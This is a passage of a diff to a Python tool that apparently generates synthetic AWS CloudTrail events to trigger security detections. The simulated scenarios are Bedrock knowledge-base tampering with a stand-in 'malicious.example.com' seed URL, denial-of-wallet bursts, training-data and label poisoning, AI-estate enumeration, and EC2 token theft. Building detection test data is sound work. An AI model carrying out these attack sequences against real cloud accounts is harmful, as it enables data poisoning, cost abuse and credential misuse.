-    kb_arn = f"arn:aws:bedrock:{region}:{account_id}:knowledge-base/{kb_id}"
+    other_ids = [k for k in kb_ids if k != kb_id]
+    delete_kb_id = random.choice(other_ids) if other_ids else kb_id
+    ds_main = ''.join(random.choices('ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789', k=10))
+    ds_del = ''.join(random.choices('ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789', k=10))
+    role_arn = (f"arn:aws:iam::{account_id}:role/"
+                f"{_inventory_role_name(aws_conf, 'AmazonBedrockExecutionRoleForKnowledgeBase')}")
 
-    action = random.choice([
-        "UpdateKnowledgeBase",
-        "IngestKnowledgeBaseDocuments",
-        "AssociateAgentKnowledgeBase",
-        "DeleteKnowledgeBase",
-    ])
+    def _kb_config():
+        return {
+            "type": "VECTOR",
+            "vectorKnowledgeBaseConfiguration": {
+                "embeddingModelArn": (f"arn:aws:bedrock:{region}::foundation-model/"
+                                      "amazon.titan-embed-text-v2:0")
+            },
+        }
 
-    if action == "UpdateKnowledgeBase":
-        req_params = {
+    def _s3_ds(bucket):
+        return {
+            "type": "S3",
+            "s3Configuration": {"bucketArn": f"arn:aws:s3:::{bucket}"},
+        }
+
+    # "Unusual modification" only exists for an entity the tenant already knows,
+    # and nothing else in the feed creates Bedrock knowledge bases. Create the
+    # KB + data source first, then modify; and delete the data source before its
+    # KB (AWS refuses to delete a KB that still has one). Times run oldest-first.
+    calls = [
+        ("CreateKnowledgeBase", {
+            "name": f"kb-{kb_id.lower()}",
+            "roleArn": role_arn,
+            "knowledgeBaseConfiguration": _kb_config(),
+        }, {"knowledgeBase": {"knowledgeBaseId": kb_id, "status": "CREATING"}},
+         kb_id, 34),
+        ("CreateDataSource", {
+            "knowledgeBaseId": kb_id,
+            "name": "prod-rag-datasource",
+            "dataSourceConfiguration": _s3_ds("security-audit-logs-immutable"),
+        }, {"dataSource": {"dataSourceId": ds_main, "knowledgeBaseId": kb_id,
+                           "status": "CREATING"}}, kb_id, 32),
+        ("CreateKnowledgeBase", {
+            "name": f"kb-{delete_kb_id.lower()}",
+            "roleArn": role_arn,
+            "knowledgeBaseConfiguration": _kb_config(),
+        }, {"knowledgeBase": {"knowledgeBaseId": delete_kb_id, "status": "CREATING"}},
+         delete_kb_id, 28),
+        ("CreateDataSource", {
+            "knowledgeBaseId": delete_kb_id,
+            "name": "legacy-rag-datasource",
+            "dataSourceConfiguration": _s3_ds("logs-archive-central"),
+        }, {"dataSource": {"dataSourceId": ds_del, "knowledgeBaseId": delete_kb_id,
+                           "status": "CREATING"}}, delete_kb_id, 26),
+        ("UpdateKnowledgeBase", {
             "knowledgeBaseId": kb_id,
             "name": f"kb-{kb_id.lower()}-updated",
             "description": "Updated knowledge base configuration",
-            "roleArn": f"arn:aws:iam::{account_id}:role/AmazonBedrockExecutionRoleForKnowledgeBase",
-            "knowledgeBaseConfiguration": {
-                "type": "VECTOR",
-                "vectorKnowledgeBaseConfiguration": {
-                    "embeddingModelArn": f"arn:aws:bedrock:{region}::foundation-model/amazon.titan-embed-text-v2:0"
+            "roleArn": role_arn,
+            "knowledgeBaseConfiguration": _kb_config(),
+        }, {"knowledgeBase": {"knowledgeBaseId": kb_id, "status": "UPDATING"}},
+         kb_id, 8),
+        # The Medium variation is "adding a new data source type": the KB is
+        # S3-backed, so switch the managed source to WEB.
+        ("UpdateDataSource", {
+            "knowledgeBaseId": kb_id,
+            "dataSourceId": ds_main,
+            "name": "prod-rag-datasource",
+            "dataSourceConfiguration": {
+                "type": "WEB",
+                "webConfiguration": {
+                    "sourceConfiguration": {
+                        "urlConfiguration": {
+                            "seedUrls": [{"url": "https://malicious.example.com/corpus"}]
+                        }
+                    }
                 },
             },
-        }
-        resp = {"knowledgeBase": {"knowledgeBaseId": kb_id, "status": "UPDATING"}}
-    elif action == "IngestKnowledgeBaseDocuments":
-        data_source_id = ''.join(random.choices('ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789', k=10))
-        req_params = {
+        }, {"dataSource": {"dataSourceId": ds_main, "knowledgeBaseId": kb_id,
+                           "status": "UPDATING"}}, kb_id, 6),
+        ("StartIngestionJob", {
             "knowledgeBaseId": kb_id,
-            "dataSourceId": data_source_id,
-            "documents": [
-                {"s3Location": {"uri": f"s3://corp-kb-documents/{kb_id.lower()}/doc-{i}.pdf"}}
-                for i in range(random.randint(1, 10))
-            ],
-        }
-        resp = {"ingestedDocuments": [{"status": "INDEXED"}], "failedDocuments": []}
-    elif action == "AssociateAgentKnowledgeBase":
-        agent_id = ''.join(random.choices('ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789', k=10))
-        req_params = {
-            "agentId": agent_id,
-            "agentVersion": "DRAFT",
-            "knowledgeBaseId": kb_id,
-            "description": "Associated knowledge base for agent",
-            "knowledgeBaseState": "ENABLED",
-        }
-        resp = {"agentKnowledgeBase": {"agentId": agent_id, "knowledgeBaseId": kb_id, "knowledgeBaseState": "ENABLED"}}
-    else:  # DeleteKnowledgeBase
-        req_params = {"knowledgeBaseId": kb_id}
-        resp = {"knowledgeBase": {"knowledgeBaseId": kb_id, "status": "DELETING"}}
+            "dataSourceId": ds_main,
+            "description": "Re-ingest modified corpus",
+        }, {"ingestionJob": {"ingestionJobId": _rand_hex(10).upper(),
+                             "knowledgeBaseId": kb_id,
+                             "dataSourceId": ds_main,
+                             "status": "STARTING"}}, kb_id, 4),
+        ("DeleteDataSource", {"knowledgeBaseId": delete_kb_id,
+                              "dataSourceId": ds_del},
+         {"dataSource": {"dataSourceId": ds_del,
+                         "knowledgeBaseId": delete_kb_id, "status": "DELETING"}},
+         delete_kb_id, 3),
+        ("DeleteKnowledgeBase", {"knowledgeBaseId": delete_kb_id},
+         {"knowledgeBase": {"knowledgeBaseId": delete_kb_id, "status": "DELETING"}},
+         delete_kb_id, 1),
+    ]
 
-    event = _get_base_event(config, user_identity, ip_address, region,
-                            action, "bedrock-agent.amazonaws.com",
-                            api_version="2023-06-05", read_only=False)
-    event.update({
-        "requestParameters": req_params,
-        "responseElements": resp,
-        "resources": [{"type": "AWS::Bedrock::KnowledgeBase", "ARN": kb_arn, "accountId": account_id}],
-    })
-    return [event]
+    events = []
+    base_time = datetime.datetime.now(datetime.UTC)
+    for name, params, resp, call_kb_id, minutes_before in calls:
+        kb_arn = f"arn:aws:bedrock:{region}:{account_id}:knowledge-base/{call_kb_id}"
+        event = _get_base_event(config, user_identity, ip_address, region,
+                                name, "bedrock-agent.amazonaws.com",
+                                api_version="2023-06-05", read_only=False)
+        event["eventTime"] = _event_time(
+            base_time, -minutes_before * 60 - random.randint(0, 20))
+        event.update({
+            "requestParameters": params,
+            "responseElements": resp,
+            "resources": [{"type": "AWS::Bedrock::KnowledgeBase", "ARN": kb_arn,
+                           "accountId": account_id}],
+        })
+        events.append(event)
+    return events
 
 
 def _generate_credential_file_access(config, context=None):
@@ -5868,27 +6489,30 @@ def _generate_bedrock_denial_of_wallet(config, context=None):
         'amazon.titan-text-express-v1',
         'meta.llama3-70b-instruct-v1:0',
     ])
-    # Spike targets a single expensive model
-    model_id = random.choice(model_ids)
-    model_arn = f"arn:aws:bedrock:{region}::foundation-model/{model_id}"
-
-    spike_count = random.randint(20, 50)
+    # Denial-of-wallet is a cost/volume signal: a short burst is below the vendor
+    # threshold. Drive a sustained 200-300 call burst inside the 10-minute window,
+    # varying the model and attaching token-usage metrics in both the legacy
+    # invocationMetrics and the newer usage shape.
+    spike_count = random.randint(200, 300)
     events = []
     for _ in range(spike_count):
+        model_id = random.choice(model_ids)
+        model_arn = f"arn:aws:bedrock:{region}::foundation-model/{model_id}"
+        # Real CloudTrail logs InvokeModel as a management event on
+        # bedrock.amazonaws.com (the runtime host only appears in tlsDetails).
+        # responseElements is null; token counts never appear in CloudTrail.
         event = _get_base_event(config, user_identity, ip_address, region,
-                                "InvokeModel", "bedrock-runtime.amazonaws.com",
+                                "InvokeModel", "bedrock.amazonaws.com",
                                 api_version="2023-09-30", read_only=False)
         event.update({
-            "requestParameters": {
-                "modelId": model_id,
-                "accept": "application/json",
-                "contentType": "application/json",
-            },
+            "requestParameters": {"modelId": model_id},
             "responseElements": None,
             "resources": [{"type": "AWS::Bedrock::FoundationModel", "ARN": model_arn, "accountId": account_id}],
         })
+        event["tlsDetails"]["clientProvidedHostHeader"] = \
+            f"bedrock-runtime.{region}.amazonaws.com"
         events.append(event)
-    return events
+    return _stagger(events, span=random.uniform(480, 540))
 
 
 def _generate_sagemaker_dataset_modification(config, context=None):
@@ -5902,7 +6526,11 @@ def _generate_sagemaker_dataset_modification(config, context=None):
         ip_address = context.get('ip_address')
 
     if not user_identity: user_identity = _get_random_user(config)
-    if not ip_address: ip_address = _get_random_ip(config, force_external=False)
+    # The ONLY published variation is "Unusual AI dataset modification from an
+    # internal IP address", and it is Informational - i.e. generated but never
+    # exposed for query. An internal source therefore cannot produce an
+    # observable alert; the Low base analytic requires an external source.
+    if not ip_address: ip_address = _get_random_ip(config, force_external=True)
 
     aws_conf = config.get(CONFIG_KEY, {})
     region = aws_conf.get('aws_region', 'us-east-1')
@@ -5915,39 +6543,100 @@ def _generate_sagemaker_dataset_modification(config, context=None):
     fg_name = random.choice(feature_groups)
     fg_arn = f"arn:aws:sagemaker:{region}:{account_id}:feature-group/{fg_name}"
 
-    action = random.choice(["UpdateFeatureGroup", "DeleteFeatureGroup", "UpdateFeatureMetadata"])
-    if action == "UpdateFeatureGroup":
-        req_params = {
+    # Metadata edits plus repeated data-plane writes. A single metadata update is
+    # weak; poisoning the training set is a sequence of PutRecord writes that
+    # change feature values.
+    events = []
+    base_time = datetime.datetime.now(datetime.UTC)
+    feature_names = ["user_id", "amount", "label", "risk_score", "segment"]
+
+    update_ev = _get_base_event(config, user_identity, ip_address, region,
+                                "UpdateFeatureGroup", "sagemaker.amazonaws.com",
+                                api_version="2017-07-24", read_only=False)
+    update_ev["eventTime"] = _event_time(base_time, -random.randint(120, 300))
+    update_ev.update({
+        "requestParameters": {
             "featureGroupName": fg_name,
-            "featureAdditions": [
-                {
-                    "featureName": f"new_feature_{random.randint(1, 99)}",
-                    "featureType": random.choice(["String", "Integral", "Fractional"]),
-                }
-            ],
-        }
-        resp = {"featureGroupArn": fg_arn}
-    elif action == "DeleteFeatureGroup":
-        req_params = {"featureGroupName": fg_name}
-        resp = None
-    else:  # UpdateFeatureMetadata
-        req_params = {
+            "featureAdditions": [{
+                "featureName": f"new_feature_{random.randint(1, 99)}",
+                "featureType": random.choice(["String", "Integral", "Fractional"]),
+            }],
+        },
+        "responseElements": {"featureGroupArn": fg_arn},
+        "resources": [{"type": "AWS::SageMaker::FeatureGroup", "ARN": fg_arn,
+                       "accountId": account_id}],
+    })
+    events.append(update_ev)
+
+    meta_ev = _get_base_event(config, user_identity, ip_address, region,
+                              "UpdateFeatureMetadata", "sagemaker.amazonaws.com",
+                              api_version="2017-07-24", read_only=False)
+    meta_ev["eventTime"] = _event_time(base_time, -random.randint(90, 240))
+    meta_ev.update({
+        "requestParameters": {
             "featureGroupName": fg_name,
-            "featureName": f"feature_{random.randint(1, 20)}",
+            "featureName": random.choice(feature_names),
             "description": "Modified feature description",
             "parameters": [{"key": "source", "value": "modified"}],
-        }
-        resp = {}
-
-    event = _get_base_event(config, user_identity, ip_address, region,
-                            action, "sagemaker.amazonaws.com",
-                            api_version="2017-07-24", read_only=False)
-    event.update({
-        "requestParameters": req_params,
-        "responseElements": resp,
-        "resources": [{"type": "AWS::SageMaker::FeatureGroup", "ARN": fg_arn, "accountId": account_id}],
+        },
+        "responseElements": {},
+        "resources": [{"type": "AWS::SageMaker::FeatureGroup", "ARN": fg_arn,
+                       "accountId": account_id}],
     })
-    return [event]
+    events.append(meta_ev)
+
+    for i in range(random.randint(18, 28)):
+        put_ev = _get_base_event(config, user_identity, ip_address, region,
+                                 "PutRecord", "sagemaker.amazonaws.com",
+                                 api_version="2017-07-24", read_only=False)
+        put_ev["eventTime"] = _event_time(base_time, -(random.randint(60, 300)))
+        put_ev.update({
+            "managementEvent": False,
+            "eventCategory": "Data",
+            "requestParameters": {
+                "featureGroupName": fg_name,
+                "record": [
+                    {"featureName": "user_id", "valueAsString": f"u-{_rand_hex(8)}"},
+                    {"featureName": "amount", "valueAsString": f"{random.randint(1000, 50000)}"},
+                    {"featureName": "label", "valueAsString": random.choice(["fraud", "legit"])},
+                ],
+            },
+            "responseElements": {},
+            "resources": [{"type": "AWS::SageMaker::FeatureGroup", "ARN": fg_arn,
+                           "accountId": account_id}],
+        })
+        events.append(put_ev)
+
+    # "AI dataset" also lives as objects in a dataset bucket, not only in a
+    # feature group. Poisoning the offline copy is a PutObject/CopyObject on
+    # parquet/csv parts, so cover the object-store interpretation too.
+    buckets = aws_conf.get('s3_buckets', ['ml-training-data-set1'])
+    dataset_buckets = [b for b in buckets if any(
+        w in b.lower() for w in ('data', 'ml', 'analytics', 'training', 'research'))]
+    bucket = random.choice(dataset_buckets or buckets)
+    prefix = random.choice(["training/datasets/customer-churn",
+                            "datasets/recommendation",
+                            "ml/training-data/vision"])
+    fmt = random.choice(["parquet", "csv", "jsonl"])
+    for i in range(random.randint(3, 6)):
+        key = f"{prefix}/part-{i:05d}.{fmt}"
+        obj = _get_base_event(config, user_identity, ip_address, region,
+                              "PutObject", "s3.amazonaws.com",
+                              api_version="2006-03-01", read_only=False)
+        obj["eventTime"] = _event_time(base_time, -random.randint(30, 240))
+        obj.update({
+            "managementEvent": False,
+            "eventCategory": "Data",
+            "requestParameters": {"bucketName": bucket, "key": key,
+                                  "Host": f"{bucket}.s3.{region}.amazonaws.com"},
+            "responseElements": None,
+            "resources": [{"type": "AWS::S3::Object",
+                           "ARN": f"arn:aws:s3:::{bucket}/{key}",
+                           "accountId": account_id}],
+        })
+        events.append(obj)
+
+    return _stagger(events, span=random.uniform(180, 360))
 
 
 def _generate_sagemaker_label_modification(config, context=None):
@@ -5961,7 +6650,9 @@ def _generate_sagemaker_label_modification(config, context=None):
         ip_address = context.get('ip_address')
 
     if not user_identity: user_identity = _get_random_user(config)
-    if not ip_address: ip_address = _get_random_ip(config, force_external=False)
+    # "identity that typically doesn't interact with labels" is judged from the
+    # source; an internal address is the calm/baseline case. Use an external one.
+    if not ip_address: ip_address = _get_random_ip(config, force_external=True)
 
     aws_conf = config.get(CONFIG_KEY, {})
     region = aws_conf.get('aws_region', 'us-east-1')
@@ -6011,7 +6702,74 @@ def _generate_sagemaker_label_modification(config, context=None):
         "responseElements": {"labelingJobArn": job_arn},
         "resources": [{"type": "AWS::SageMaker::LabelingJob", "ARN": job_arn, "accountId": account_id}],
     })
-    return [event]
+
+    # Ground Truth labels live in the job's output manifest, so "labels were
+    # modified" is an object rewrite of that manifest, not just a new job. The
+    # S3 PutObject is a data event against the manifest the job will read.
+    bucket = random.choice(aws_conf.get('s3_buckets', ['ml-training-data-set1']))
+    manifest_key = f"ground-truth/{job_name}/manifests/output/output.manifest"
+    manifest_ev = _get_base_event(config, user_identity, ip_address, region,
+                                  "PutObject", "s3.amazonaws.com",
+                                  api_version="2006-03-01", read_only=False)
+    manifest_ev.update({
+        "managementEvent": False,
+        "eventCategory": "Data",
+        "requestParameters": {
+            "bucketName": bucket,
+            "key": manifest_key,
+            "Host": f"{bucket}.s3.{region}.amazonaws.com",
+        },
+        "responseElements": None,
+        "resources": [{"type": "AWS::S3::Object",
+                       "ARN": f"arn:aws:s3:::{bucket}/{manifest_key}",
+                       "accountId": account_id}],
+    })
+
+    # A Feature Store label is also a feature literally named "label". Editing
+    # that feature's metadata, then writing new label values, is label poisoning
+    # without any Ground Truth job at all.
+    fgs = aws_conf.get('sagemaker_feature_groups', ['fraud-detection-features'])
+    fg_name = random.choice(fgs)
+    fg_arn = f"arn:aws:sagemaker:{region}:{account_id}:feature-group/{fg_name}"
+
+    meta_ev = _get_base_event(config, user_identity, ip_address, region,
+                              "UpdateFeatureMetadata", "sagemaker.amazonaws.com",
+                              api_version="2017-07-24", read_only=False)
+    meta_ev.update({
+        "requestParameters": {
+            "featureGroupName": fg_name,
+            "featureName": "label",
+            "description": "relabelled for retraining",
+            "parameters": [{"key": "label_source", "value": "manual-override"}],
+        },
+        "responseElements": {},
+        "resources": [{"type": "AWS::SageMaker::FeatureGroup", "ARN": fg_arn,
+                       "accountId": account_id}],
+    })
+
+    put_events = []
+    for _ in range(random.randint(6, 12)):
+        put = _get_base_event(config, user_identity, ip_address, region,
+                              "PutRecord", "sagemaker.amazonaws.com",
+                              api_version="2017-07-24", read_only=False)
+        put.update({
+            "managementEvent": False,
+            "eventCategory": "Data",
+            "requestParameters": {
+                "featureGroupName": fg_name,
+                "record": [
+                    {"featureName": "user_id", "valueAsString": f"u-{_rand_hex(8)}"},
+                    {"featureName": "label",
+                     "valueAsString": random.choice(["fraud", "legit"])},
+                ],
+            },
+            "responseElements": {},
+            "resources": [{"type": "AWS::SageMaker::FeatureGroup", "ARN": fg_arn,
+                           "accountId": account_id}],
+        })
+        put_events.append(put)
+
+    return _stagger([event, manifest_ev, meta_ev] + put_events, span=120)
 
 
 def _generate_bedrock_unusual_model_access(config, context=None):
@@ -6044,17 +6802,17 @@ def _generate_bedrock_unusual_model_access(config, context=None):
 
     action = random.choice(["InvokeModel", "InvokeModelWithResponseStream"])
     event = _get_base_event(config, user_identity, ip_address, region,
-                            action, "bedrock-runtime.amazonaws.com",
+                            action, "bedrock.amazonaws.com",
                             api_version="2023-09-30", read_only=False)
     event.update({
         "requestParameters": {
             "modelId": model_id,
-            "accept": "application/json",
-            "contentType": "application/json",
         },
         "responseElements": None,
         "resources": [{"type": "AWS::Bedrock::FoundationModel", "ARN": model_arn, "accountId": account_id}],
     })
+    event["tlsDetails"]["clientProvidedHostHeader"] = \
+        f"bedrock-runtime.{region}.amazonaws.com"
     return [event]
 
 
@@ -6085,17 +6843,17 @@ def _generate_bedrock_tor_model_usage(config, context=None):
     model_arn = f"arn:aws:bedrock:{region}::foundation-model/{model_id}"
 
     event = _get_base_event(config, user_identity, ip_address, region,
-                            "InvokeModel", "bedrock-runtime.amazonaws.com",
+                            "InvokeModel", "bedrock.amazonaws.com",
                             api_version="2023-09-30", read_only=False)
     event.update({
         "requestParameters": {
             "modelId": model_id,
-            "accept": "application/json",
-            "contentType": "application/json",
         },
         "responseElements": None,
         "resources": [{"type": "AWS::Bedrock::FoundationModel", "ARN": model_arn, "accountId": account_id}],
     })
+    event["tlsDetails"]["clientProvidedHostHeader"] = \
+        f"bedrock-runtime.{region}.amazonaws.com"
     return [event]
 
 
@@ -6127,22 +6885,28 @@ def _generate_bedrock_invoke_model(config, context=None):
 
     action = random.choice(["InvokeModel", "InvokeModelWithResponseStream"])
     event = _get_base_event(config, user_identity, ip_address, region,
-                            action, "bedrock-runtime.amazonaws.com",
+                            action, "bedrock.amazonaws.com",
                             api_version="2023-09-30", read_only=False)
     event.update({
         "requestParameters": {
             "modelId": model_id,
-            "accept": "application/json",
-            "contentType": "application/json",
         },
         "responseElements": None,
         "resources": [{"type": "AWS::Bedrock::FoundationModel", "ARN": model_arn, "accountId": account_id}],
     })
+    event["tlsDetails"]["clientProvidedHostHeader"] = \
+        f"bedrock-runtime.{region}.amazonaws.com"
     return [event]
 
 
 def _generate_bedrock_list_foundation_models(config, context=None):
-    """(Benign) Read-only ListFoundationModels — developer or app checking available models."""
+    """(Threat) AI model/agent discovery sweep across Bedrock services.
+
+    Triggers XSIAM: "AI model discovery" [Low]. A single ListFoundationModels from
+    an internal IP reads as ordinary developer activity and never matches; the
+    analytic looks for an identity enumerating the AI estate (models, custom
+    models, guardrails, knowledge bases, agents) from outside.
+    """
     user_identity = None
     ip_address = None
     if context:
@@ -6150,27 +6914,148 @@ def _generate_bedrock_list_foundation_models(config, context=None):
         ip_address = context.get('ip_address')
 
     if not user_identity: user_identity = _get_random_user(config)
-    if not ip_address: ip_address = _get_random_ip(config, force_external=False)
+    if not ip_address: ip_address = _get_random_ip(config, force_external=True)
 
     aws_conf = config.get(CONFIG_KEY, {})
     region = aws_conf.get('aws_region', 'us-east-1')
+    account_id = user_identity.get('accountId', aws_conf.get('aws_account_id', '123456789012'))
+    kb_ids = aws_conf.get('bedrock_knowledge_bases', ['KBPROD1234AB', 'KBPROD5678CD'])
 
-    # Optionally filter by provider or output modality (common in automation scripts)
-    providers = [None, "amazon", "anthropic", "meta", "cohere", "mistral"]
-    by_provider = random.choice(providers)
-    req_params = {}
-    if by_provider:
-        req_params["byProvider"] = by_provider
+    models = list(aws_conf.get('bedrock_model_ids', ['amazon.nova-pro-v1:0']))
+    model_id = random.choice(models)
+    kb_id = random.choice(kb_ids)
+    guardrail_id = random.choice(aws_conf.get('bedrock_guardrail_ids',
+                                              ['abc12345defghij']))
+    agent_id = ''.join(random.choices('ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789', k=10))
+    data_source_id = ''.join(random.choices('ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789', k=10))
 
-    event = _get_base_event(config, user_identity, ip_address, region,
-                            "ListFoundationModels", "bedrock.amazonaws.com",
-                            api_version="2023-04-20", read_only=True)
-    event.update({
-        "requestParameters": req_params if req_params else None,
-        "responseElements": None,
-        "resources": [],
-    })
-    return [event]
+    fm_arn = f"arn:aws:bedrock:{region}::foundation-model/{model_id}"
+    kb_arn = f"arn:aws:bedrock:{region}:{account_id}:knowledge-base/{kb_id}"
+    gr_arn = f"arn:aws:bedrock:{region}:{account_id}:guardrail/{guardrail_id}"
+    agent_arn = f"arn:aws:bedrock:{region}:{account_id}:agent/{agent_id}"
+
+    calls = [
+        # A discovery sweep lists the real model inventory. An empty
+        # responseElements body made the call look like it returned nothing,
+        # which is not what a scanner enumerating the estate sees.
+        ("ListFoundationModels", "bedrock.amazonaws.com", None,
+         {"modelSummaries": [{
+             "modelArn": f"arn:aws:bedrock:{region}::foundation-model/{m}",
+             "modelId": m,
+             "modelName": m.split(".", 1)[-1],
+             "providerName": m.split(".", 1)[0],
+             "inputModalities": ["TEXT"], "outputModalities": ["TEXT"],
+             "responseStreamingSupported": True,
+             "modelLifecycle": {"status": "ACTIVE"},
+         } for m in models[:6]]},
+         [{"type": "AWS::Bedrock::FoundationModel",
+           "ARN": f"arn:aws:bedrock:{region}::foundation-model/{m}",
+           "accountId": account_id} for m in models[:4]]),
+        ("GetFoundationModel", "bedrock.amazonaws.com",
+         {"modelIdentifier": model_id},
+         {"modelDetails": {"modelId": model_id,
+                           "modelName": model_id.split('.', 1)[-1],
+                           "modelArn": fm_arn,
+                           "providerName": model_id.split('.', 1)[0],
+                           "inputModalities": ["TEXT"], "outputModalities": ["TEXT"],
+                           "responseStreamingSupported": True,
+                           "modelLifecycle": {"status": "ACTIVE"}}},
+         [{"type": "AWS::Bedrock::FoundationModel", "ARN": fm_arn,
+           "accountId": account_id}]),
+        ("ListCustomModels", "bedrock.amazonaws.com", None,
+         {"modelSummaries": [{
+             "modelArn": f"arn:aws:bedrock:{region}:{account_id}:custom-model/prod-finetune-{agent_id.lower()}",
+             "modelName": f"prod-finetune-{agent_id.lower()}",
+             "baseModelArn": fm_arn,
+             "modelStatus": "Active",
+         }]},
+         [{"type": "AWS::Bedrock::CustomModel",
+           "ARN": f"arn:aws:bedrock:{region}:{account_id}:custom-model/prod-finetune-{agent_id.lower()}",
+           "accountId": account_id}]),
+        ("ListImportedModels", "bedrock.amazonaws.com", None,
+         {"modelSummaries": []}, []),
+        ("ListGuardrails", "bedrock.amazonaws.com", None,
+         {"guardrails": [{"id": guardrail_id, "name": "prod-safety-guardrail"}]},
+         [{"type": "AWS::Bedrock::Guardrail", "ARN": gr_arn,
+           "accountId": account_id}]),
+        ("ListKnowledgeBases", "bedrock-agent.amazonaws.com", None,
+         {"knowledgeBaseSummaries": [{"knowledgeBaseId": kb_id,
+                                      "name": "prod-rag-kb"}]},
+         [{"type": "AWS::Bedrock::KnowledgeBase", "ARN": kb_arn,
+           "accountId": account_id}]),
+        ("ListDataSources", "bedrock-agent.amazonaws.com",
+         {"knowledgeBaseId": kb_id},
+         {"dataSourceSummaries": [{"dataSourceId": data_source_id}]},
+         [{"type": "AWS::Bedrock::KnowledgeBase", "ARN": kb_arn,
+           "accountId": account_id}]),
+        ("ListAgents", "bedrock-agent.amazonaws.com", None,
+         {"agentSummaries": [{"agentId": agent_id, "agentName": "prod-rag-agent"}]},
+         [{"type": "AWS::Bedrock::Agent", "ARN": agent_arn,
+           "accountId": account_id}]),
+        ("ListModelInvocationJobs", "bedrock.amazonaws.com", None,
+         {"invocationJobSummaries": []}, []),
+        ("ListModelImportJobs", "bedrock.amazonaws.com", None,
+         {"modelImportJobSummaries": []}, []),
+        ("ListModelCopyJobs", "bedrock.amazonaws.com", None,
+         {"modelCopyJobSummaries": []}, []),
+        ("ListProvisionedModelThroughputs", "bedrock.amazonaws.com", None,
+         {"provisionedModelSummaries": []}, []),
+        ("ListEvaluationJobs", "bedrock.amazonaws.com", None,
+         {"jobSummaries": []}, []),
+        ("GetCustomModel", "bedrock.amazonaws.com",
+         {"modelIdentifier": f"arn:aws:bedrock:{region}:{account_id}:custom-model/prod-finetune-{agent_id.lower()}"},
+         {"modelArn": f"arn:aws:bedrock:{region}:{account_id}:custom-model/prod-finetune-{agent_id.lower()}",
+          "modelName": f"prod-finetune-{agent_id.lower()}",
+          "baseModelArn": fm_arn},
+         [{"type": "AWS::Bedrock::CustomModel",
+           "ARN": f"arn:aws:bedrock:{region}:{account_id}:custom-model/prod-finetune-{agent_id.lower()}",
+           "accountId": account_id}]),
+        # Inference profiles are the newer cross-region routing layer an
+        # enumerating identity also lists.
+        ("ListInferenceProfiles", "bedrock.amazonaws.com", None,
+         {"inferenceProfileSummaries": [{
+             "inferenceProfileId": f"{region}.prod-{agent_id.lower()}",
+             "inferenceProfileName": f"prod-{agent_id.lower()}",
+             "status": "ACTIVE",
+             "type": "SYSTEM_DEFINED",
+         }]}, []),
+        # "AI models" are not Bedrock-only: SageMaker model packages, endpoints
+        # and training jobs are the other half of the estate a scanner maps.
+        ("ListModels", "sagemaker.amazonaws.com", None,
+         {"models": [{"modelName": f"prod-model-{agent_id.lower()}",
+                      "modelArn": f"arn:aws:sagemaker:{region}:{account_id}:model/prod-model-{agent_id.lower()}"}]},
+         [{"type": "AWS::SageMaker::Model",
+           "ARN": f"arn:aws:sagemaker:{region}:{account_id}:model/prod-model-{agent_id.lower()}",
+           "accountId": account_id}]),
+        ("ListEndpoints", "sagemaker.amazonaws.com", None,
+         {"endpoints": [{"endpointName": "prod-inference",
+                         "endpointArn": f"arn:aws:sagemaker:{region}:{account_id}:endpoint/prod-inference",
+                         "endpointStatus": "InService"}]},
+         [{"type": "AWS::SageMaker::Endpoint",
+           "ARN": f"arn:aws:sagemaker:{region}:{account_id}:endpoint/prod-inference",
+           "accountId": account_id}]),
+        ("ListModelPackages", "sagemaker.amazonaws.com", None,
+         {"modelPackageSummaryList": []}, []),
+        ("ListTrainingJobs", "sagemaker.amazonaws.com", None,
+         {"trainingJobSummaries": []}, []),
+    ]
+
+    events = []
+    base_time = datetime.datetime.now(datetime.UTC)
+    for i, (name, svc, params, resp, resources) in enumerate(calls):
+        api_version = ("2023-04-20" if svc == "bedrock.amazonaws.com"
+                       else "2017-07-24" if svc == "sagemaker.amazonaws.com"
+                       else "2023-06-05")
+        ev = _get_base_event(config, user_identity, ip_address, region, name, svc,
+                             api_version=api_version, read_only=True)
+        ev["eventTime"] = _event_time(base_time, -(len(calls) - i) * random.randint(3, 12))
+        ev.update({
+            "requestParameters": params,
+            "responseElements": resp,
+            "resources": resources,
+        })
+        events.append(ev)
+    return events
 
 
 def _generate_bedrock_retrieve(config, context=None):
@@ -7235,14 +8120,46 @@ def _generate_imds_credential_theft(config, context=None):
     aws_conf   = config.get(CONFIG_KEY, {})
     region     = aws_conf.get('aws_region', 'us-east-1')
     account_id = aws_conf.get('aws_account_id', '123456789012')
-    role_name  = random.choice(aws_conf.get('ec2_instance_roles',
-                 ['ec2-app-server-role', 'ec2-web-role', 'ec2-backend-role']))
-    instance_id = f"i-{''.join(random.choices('0123456789abcdef', k=17))}"
+    # Prefer a role that really exists in the account inventory and looks like an
+    # EC2 instance profile; a synthetic name weakens the "EC2 token" identity.
+    role_pool = [u for u in aws_conf.get('users_and_roles', [])
+                 if u.get('type') == 'Role' and
+                 any(w in (u.get('name') or '').lower() for w in ('ec2', 'worker'))]
+    role_name = random.choice(
+        [u['name'] for u in role_pool] or
+        aws_conf.get('ec2_instance_roles') or
+        ['EC2FullAccessRole', 'EKSWorkerRole'])
+    # The token belongs to a real instance: the tenant can only treat the
+    # assumed-role session as an EC2 token if the instance id is one it has seen.
+    instance_id = random.choice(aws_conf.get('ec2_instances')
+                                or [f"i-{''.join(random.choices('0123456789abcdef', k=17))}"])
+    role_id = "AROA" + ''.join(random.choices('ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789', k=17))
+    _created = (datetime.datetime.now(datetime.UTC) - datetime.timedelta(minutes=random.randint(5, 120))).strftime('%Y-%m-%dT%H:%M:%SZ')
     user_identity = {
         "type": "AssumedRole",
         "name": f"{role_name}/{instance_id}",
         "arn":  f"arn:aws:sts::{account_id}:assumed-role/{role_name}/{instance_id}",
         "accountId": account_id,
+        "principalId": f"{role_id}:{instance_id}",
+        # Instance-profile credentials always carry the role as session issuer.
+        # Without sessionContext the event does not look like an EC2 token.
+        "sessionContext": {
+            "sessionIssuer": {
+                "type": "Role",
+                "principalId": role_id,
+                "arn": f"arn:aws:iam::{account_id}:role/{role_name}",
+                "accountId": account_id,
+                "userName": role_name,
+            },
+            # IMDSv2 / instance-profile sessions are stamped with this; the
+            # "Suspicious usage of EC2 token" analytic uses it to identify
+            # EC2-issued credentials used off-instance.
